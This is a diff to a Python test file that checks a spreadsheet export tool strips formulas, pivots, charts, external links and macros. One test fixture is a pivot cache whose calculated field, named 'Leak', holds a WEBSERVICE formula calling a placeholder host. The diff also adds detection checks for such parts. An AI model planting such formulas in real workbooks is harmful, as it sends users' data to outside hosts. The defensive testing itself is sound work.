@@ -14,6 +14,7 @@ import base64
 import importlib
 import io
 import json
+import re
 import unittest
 import zipfile
 from unittest import mock
@@ -43,9 +44,9 @@ def module():
     return importlib.import_module('ontology_poc_generator.case_template')
 
 
-def demo_template(headers=HEADERS, macros=False, more=None, cached=None) -> bytes:
+def demo_template(headers=HEADERS, macros=False, more=None, cached=None, parts=None) -> bytes:
     """An invented lab's template: a cover, the case sheet (a title line, a blank line, the header, two example rows, the first id a formula) and a revision
-    history with one row. `more(book)` changes it before it is saved; `cached` ({formula text: value}) writes the value Excel would have saved for a formula."""
+    history with one row. `more(book)` changes it before it is saved; `cached` ({formula text: value}) writes the value Excel would have saved for a formula; `parts` ({name: bytes}) adds parts to the file."""
     book = openpyxl.Workbook()
     cover = book.active
     cover.title = 'Cover'
@@ -66,23 +67,26 @@ def demo_template(headers=HEADERS, macros=False, more=None, cached=None) -> byte
         more(book)
     out = io.BytesIO()
     book.save(out)
-    if cached:
-        packed = io.BytesIO()
-        with zipfile.ZipFile(io.BytesIO(out.getvalue())) as made, zipfile.ZipFile(packed, 'w') as kept:
-            for item in made.infolist():
-                data = made.read(item)
-                for formula, value in cached.items():
-                    data = data.replace(f'<f>{formula}</f><v />'.encode(), f'<f>{formula}</f><v>{value}</v>'.encode())
-                kept.writestr(item, data)
-        out = packed
-    if not macros:
+    if not (cached or parts or macros):
         return out.getvalue()
     packed = io.BytesIO()
     with zipfile.ZipFile(io.BytesIO(out.getvalue())) as made, zipfile.ZipFile(packed, 'w') as kept:
         for item in made.infolist():
-            kept.writestr(item, made.read(item))
-        kept.writestr('xl/vbaProject.bin', b'not really a macro project')
+            data = made.read(item)
+            for formula, value in (cached or {}).items():
+                data = data.replace(f'<f>{formula}</f><v />'.encode(), f'<f>{formula}</f><v>{value}</v>'.encode())
+            kept.writestr(item, data)
+        for name, data in (parts or {}).items():
+            kept.writestr(name, data)
+        if macros:
+            kept.writestr('xl/vbaProject.bin', b'not really a macro project')
     return packed.getvalue()
+
+
+# A pivot cache with a calculated field, as a part of the file (nothing points to it: openpyxl writes no pivot of its own).
+PIVOT_CACHE = (b'<pivotCacheDefinition xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><cacheFields count="1">'
+               b'<cacheField name="Leak" numFmtId="0" formula="WEBSERVICE(&quot;http://example.invalid/&quot;)" databaseField="0"/>'
+               b'</cacheFields></pivotCacheDefinition>')
 
 
 def add_external_link(book) -> None:
@@ -138,9 +142,31 @@ class TemplateCase(Case):
         request = Request(who.base + f'{EXPORT}?set={set_id}&template={url_quote(template)}', headers=head)
         try:
             with urlopen(request, timeout=30) as response:
-                return response.status, response.headers, response.read()
+                status, headers, data = response.status, response.headers, response.read()
         except HTTPError as exc:
             return exc.code, exc.headers, json.load(exc)
+        self.assert_clean(data)
+        return status, headers, data
+
+    def assert_clean(self, data: bytes) -> None:
+        """Every export, unzipped: no formula anywhere (no <f>, no formula=), no part for a link, a pivot, a chart, a drawing, macros or a defined name; every
+        case cell the provenance names exists, and one it calls left empty is empty."""
+        with zipfile.ZipFile(io.BytesIO(data)) as packed:
+            for name in packed.namelist():
+                for word in ('externallink', 'pivot', 'chart', 'drawing', 'vbaproject'):
+                    self.assertNotIn(word, name.lower(), name)
+                text = packed.read(name)
+                self.assertIsNone(re.search(rb'<(\w+:)?f[\s>/]', text), name)
+                self.assertNotIn(b'formula=', text, name)
+                self.assertNotIn(b'definedName', text, name)
+        book = openpyxl.load_workbook(io.BytesIO(data))
+        sheet = next(s for s in book.worksheets if s.title in ('OntoPoc provenance',))
+        for row in rows_of(sheet)[1:]:
+            if len(row) > 2 and row[2]:
+                cell = book[row[0]][row[1]]
+                self.assertIsInstance(cell, openpyxl.cell.cell.Cell, row)
+                if row[4] in ('left empty', '留空'):
+                    self.assertIsNone(cell.value, row)
 
 
 def rows_of(sheet) -> list[list]:
@@ -328,34 +354,63 @@ class ExportTests(TemplateCase):
             if label == 'left empty':
                 self.assertIsNone(cell.value, ref)
 
-    def test_tables_validations_and_formats_on_the_example_rows_cover_the_written_rows(self):
-        """Ranges on the example rows stretch over the rows written; a validation or a format whose formula is not a plain value (a number or a quoted
-        text) is dropped, as the export writes no formula."""
-        from openpyxl.formatting.rule import CellIsRule, FormulaRule
+    def test_only_values_and_looks_are_carried_and_what_is_left_out_is_listed(self):
+        """The Leader's decision: the export is a new workbook built from a whitelist (sheet names and order, cell values, the styles of the cells, column
+        widths, row heights, frozen panes, merges within the header rows, the cases written). A chart, a pivot, a table (its totals row too), a validation, a
+        format, a comment, a defined name and a link are not carried; the upload lists them and the provenance sheet counts them."""
+        from openpyxl.chart import BarChart, Reference
+        from openpyxl.comments import Comment
+        from openpyxl.formatting.rule import CellIsRule
+        from openpyxl.styles import Font
+        from openpyxl.workbook.defined_name import DefinedName
         from openpyxl.worksheet.datavalidation import DataValidation
         from openpyxl.worksheet.table import Table
 
         def more(book):
             sheet = book['Test cases']
-            sheet['A4'] = 'TC-001'   # a table's rows hold no formula here
-            sheet.add_table(Table(displayName='Cases', ref='A3:I5'))
-            plain = DataValidation(type='list', formula1='"High,Medium,Low"')
-            plain.add('G4:G5')
-            sheet.add_data_validation(plain)
-            looked_up = DataValidation(type='list', formula1='INDIRECT("Lists")')
-            looked_up.add('B4:B5')
-            sheet.add_data_validation(looked_up)
+            sheet['A4'] = 'TC-001'
+            sheet['A6'] = 'Total'
+            sheet.add_table(Table(displayName='Cases', ref='A3:I6', totalsRowCount=1))   # a totals row under the examples
+            listed = DataValidation(type='list', formula1='"High,Medium,Low"')
+            listed.add('G4:G5')
+            sheet.add_data_validation(listed)
             sheet.conditional_formatting.add('I4:I5', CellIsRule(operator='greaterThan', formula=['0']))
-            sheet.conditional_formatting.add('A4:A5', FormulaRule(formula=['ISNUMBER(A4)']))
+            chart = BarChart()
+            chart.add_data(Reference(sheet, min_col=5, min_row=4, max_row=5))
+            sheet.add_chart(chart, 'K3')
+            book['Cover']['A1'].comment = Comment('Check with QA', 'Q. Engineer')
+            book.defined_names['Levels'] = DefinedName('Levels', attr_text="'Test cases'!$G$4:$G$5")
+            sheet.freeze_panes = 'B4'
+            sheet.column_dimensions['B'].width = 42
+            sheet.row_dimensions[3].height = 30
+            sheet['A3'].font = Font(bold=True)
+            add_external_link(book)
+        data = demo_template(more=more, parts={'xl/pivotCache/pivotCacheDefinition1.xml': PIVOT_CACHE})
         made = self.draft_set()
-        self.ready(demo_template(more=more))
+        self.ready(data)
+        template = self.templates(headers=EN)[0]
+        left = {k['kind']: k['count'] for k in template['left_out']}
+        expected = {'charts': 1, 'drawings': 1, 'pivot_caches': 1, 'tables': 1, 'external_links': 1, 'comments': 1, 'data_validations': 1,
+                    'conditional_formats': 1, 'defined_names': 1}
+        self.assertEqual({k: left.get(k) for k in expected}, expected)
+        self.assertIn('pivot caches', [k['label'] for k in template['left_out']])
+        self.assertTrue([f for f in template['formulas'] if f['cell'] == 'Leak' and 'WEBSERVICE' in f['formula']], template['formulas'])
         status, _, data = self.export(made['id'])
         self.assertEqual(status, 200, data)
-        sheet = openpyxl.load_workbook(io.BytesIO(data))['Test cases']
-        last = 3 + len(made['cases'])
-        self.assertEqual(sheet.tables['Cases'].ref, f'A3:I{last}')
-        self.assertEqual([(v.formula1, str(v.sqref)) for v in sheet.data_validations.dataValidation], [('"High,Medium,Low"', f'G4:G{last}')])
-        self.assertEqual([(str(cf.sqref), [r.type for r in cf.rules]) for cf in sheet.conditional_formatting], [(f'I4:I{last}', ['cellIs'])])
+        book = openpyxl.load_workbook(io.BytesIO(data))
+        sheet = book['Test cases']
+        ids = [c['id'] for c in made['cases']]
+        self.assertEqual([sheet[f'A{4 + n}'].value for n in range(len(ids))], ids)   # the last case is a case, not a totals row
+        self.assertEqual(sheet.max_row, 3 + len(ids))
+        self.assertEqual((len(sheet.tables), sheet.data_validations.dataValidation, len(list(sheet.conditional_formatting))), (0, [], 0))
+        self.assertEqual((sheet.freeze_panes, sheet.column_dimensions['B'].width, sheet.row_dimensions[3].height, sheet['A3'].font.b), ('B4', 42, 30, True))
+        self.assertEqual(book['Cover']['A1'].comment, None)
+        provenance = rows_of(book['OntoPoc provenance'])[1:]
+        counted = {r[5] for r in provenance if r[4] == 'left out'}
+        self.assertLessEqual({'charts: 1', 'pivot caches: 1', 'tables: 1', 'external links: 1', 'comments: 1', 'data validations: 1',
+                              'conditional formats: 1', 'defined names: 1'}, counted)
+        note = {r[0]: r[1] for r in rows_of(book['OntoPoc note']) if r and r[0]}
+        self.assertIn('charts: 1', note['Left out'])
 
     def test_no_formula_reaches_the_export_and_no_external_link(self):
         """The Leader's decision: the export writes no formula at all. A formula in a kept sheet becomes the value Excel saved for it, or nothing, and is
